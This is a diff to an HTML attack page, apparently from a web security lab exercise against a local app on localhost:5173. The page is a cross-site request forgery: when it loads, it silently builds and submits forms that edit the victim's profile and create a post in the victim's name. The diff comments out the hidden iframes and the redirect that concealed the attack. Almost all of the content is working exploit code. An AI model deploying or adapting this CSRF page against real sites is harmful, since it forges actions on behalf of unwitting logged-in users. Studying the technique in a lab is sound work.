@@ -2,16 +2,15 @@
 <body>
 
 <!-- Hidden iframe receives the server response -->
-<iframe name="profileFrame" style="display:none;"></iframe>
-<iframe name="postFrame" style="display:none;"></iframe>
+<!-- <iframe name="profileFrame" style="display:none;"></iframe>
+<iframe name="postFrame" style="display:none;"></iframe> -->
 
 <script>
-    function submit_request(url, fields, target) {
+    function submit_request(url, fields) {
     var form = document.createElement("form");
 
     form.action = url;
     form.method = "post";
-    form.target = target;
     form.innerHTML = fields;
 
     document.body.appendChild(form);
@@ -31,8 +30,7 @@ function forge_requests() {
 
     submit_request(
         "http://localhost:5173/api/user/edit",
-        editFields,
-        "profileFrame"
+        editFields
     );
 
     // Second request: create a post
@@ -48,14 +46,13 @@ function forge_requests() {
 
     submit_request(
         "http://localhost:5173/api/post",
-        postFields,
-        "postFrame"
+        postFields
     );
 
-    // Redirect the victim to another page
-    setTimeout(function() {
-        window.location.href = "http://localhost:5173/";
-    }, 500);
+    // // Redirect the victim to another page
+    // setTimeout(function() {
+    //     window.location.href = "http://localhost:5173/";
+    // }, 500);
 }
 
 window.onload = forge_requests;
